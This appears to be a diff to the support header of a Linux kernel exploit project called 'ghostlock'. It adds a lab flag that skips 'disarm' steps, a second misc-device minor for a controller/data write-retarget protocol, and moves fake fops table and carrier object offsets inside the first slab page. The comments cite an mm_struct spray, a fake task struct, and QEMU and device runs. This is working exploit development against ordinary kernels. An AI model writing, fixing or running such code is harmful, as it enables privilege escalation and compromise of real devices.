@@ -35,6 +35,15 @@ namespace ghostlock::support {
      * it), and it must run on the thread that owns the pointer. */
     long ghost_disarm(const char *why, int32_t *err_out);
 
+    /* Lab only (GHOSTLOCK_LAB_SKIP_DISARM=1): skip both post-route disarms
+     * (the route's own and the worker's) for the carrier insert. The flag is
+     * armed around the insert's fork so the earlier W1 route keeps its disarm
+     * (its ghost would otherwise poison the mm_struct spray). Never set by
+     * the product. */
+    void lab_arm_skip_disarm(bool on);
+
+    bool lab_skip_disarm();
+
     long sched_setattr_tid(int32_t tid, int32_t nice_value);
 
     void put64(unsigned char *p, size_t off, uint64_t value);
@@ -89,6 +98,11 @@ namespace ghostlock::support {
     struct CarrierPagePlan {
         bool active = false;
         uint32_t minor = 0;
+        /* D's minor must differ from C's: two opens of one node both bind C
+         * (misc_open returns the first minor match), so fd_d would never reach
+         * D and the write/retarget protocol collapses. Validated in QEMU with
+         * C=127 (/dev/ashmem) and D=223 (/dev/uinput). */
+        uint32_t second_minor = 0;
         uintptr_t set = 0;      /* debugfs_u64_set */
         uintptr_t get = 0;      /* debugfs_u64_get */
         uintptr_t write = 0;    /* simple_attr_write */
@@ -109,14 +123,19 @@ namespace ghostlock::support {
         uint32_t fops_write = 0;
     };
 
-    /* Carrier objects' page offsets. 0x7000 is inside the 32 KiB slab and
-     * clear of both payload layouts: select uses below 0x1000, tcp uses
-     * 0xe80..0x6888. The format string sits at 0x7000, the fake fops table at
-     * 0x7020, controller C at 0x7060 and data D at 0x70e0. */
-    inline constexpr uint32_t kCarrierPageOff = 0x7000;
-    inline constexpr uint32_t kCarrierFopsOff = 0x7020;
-    inline constexpr uint32_t kCarrierCOff = 0x7060;
-    inline constexpr uint32_t kCarrierDOff = 0x70e0;
+    /* Carrier objects' page offsets. They must stay inside the payload's
+     * FIRST 4 KiB page: 2026-12-01 device run (disarm skipped) walked a head
+     * pointing at page+0x7060 whose bytes were zero — the skb copy covers the
+     * first page only, which is why the route's structures below 0x1000 work
+     * and a 0x7000 carrier does not. 0x800 is above the fake task's highest
+     * used field (uclamp at +0x358 => 0x758) and below 0x1000; the tcp layout
+     * needs 0xe80..0x6888 and does not use this carrier. The format string
+     * sits at 0x800, the fake fops table at 0x820, controller C at 0x860 and
+     * data D at 0x8e0. */
+    inline constexpr uint32_t kCarrierPageOff = 0x800;
+    inline constexpr uint32_t kCarrierFopsOff = 0x820;
+    inline constexpr uint32_t kCarrierCOff = 0x860;
+    inline constexpr uint32_t kCarrierDOff = 0x8e0;
 
     void arm_carrier_page(const CarrierPagePlan &plan);
 
